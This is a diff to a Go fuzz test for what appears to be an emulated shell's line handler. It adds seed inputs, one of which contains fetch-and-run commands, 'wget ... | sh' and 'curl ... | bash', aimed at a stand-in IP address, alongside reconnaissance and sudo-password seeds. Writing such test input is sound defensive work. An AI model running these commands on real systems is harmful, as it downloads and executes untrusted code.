@@ -722,8 +722,8 @@ func FuzzSSHForwardTarget(f *testing.F) {
 // each line of an exec), each cleaned and at most shellMaxLine bytes.
 func FuzzShellLine(f *testing.F) {
 	quietLog(f)
-	shellSudoDelay = 0
-	f.Cleanup(func() { shellSudoDelay = 2 * time.Second })
+	shellSudoDelay, shellNetDelay = 0, 0
+	f.Cleanup(func() { shellSudoDelay, shellNetDelay = 2*time.Second, 2*time.Second })
 	for _, mode := range []byte{0, 1, 2, 3} {
 		f.Add(append([]byte{mode}, "whoami; ls -la /etc && cat notes.txt || id\ncd /var/log; pwd; ls -l ~"...))
 		f.Add(append([]byte{mode}, "sudo -l\rpw\x7f\x03sudo id\rx\ry\rz\rexit\r"...))
@@ -731,6 +731,11 @@ func FuzzShellLine(f *testing.F) {
 		f.Add(append([]byte{mode}, "\x1b[A\x1b[200~ls\x1b[201~\r\x00\xff\xfe\x04"...))
 		f.Add(append([]byte{mode | 4}, "sudo -C"...))
 		f.Add(append([]byte{mode}, "sudo -S id\nhunter2\nsudo -Su root -n id\nx\n"...))
+		f.Add(append([]byte{mode}, "echo -e '\\x6F\\x6B\\0101\\c' $HOME \"$USER\" ${PATH}; printf '%s-%d %q\\n' a 1 b; X=1 Y=$X env; echo $X$? $$\n"...))
+		f.Add(append([]byte{mode}, "cat /proc/cpuinfo | grep name | wc -l; ps aux | grep -v grep | awk '{print $2}' | head -n 3 2>&1 >/dev/null\n"...))
+		// A glob read with no session clock (shellArgv) once panicked.
+		f.Add(append([]byte{mode}, "$\"\" )|*00000000000000000000"...))
+		f.Add(append([]byte{mode}, "cd /tmp || cd /var/run; wget http://198.51.100.7/x -O- | sh; echo x > y; curl -s 198.51.100.7:81 | bash -c 'id' &\n"...))
 	}
 	f.Fuzz(func(t *testing.T, data []byte) {
 		if len(data) == 0 {
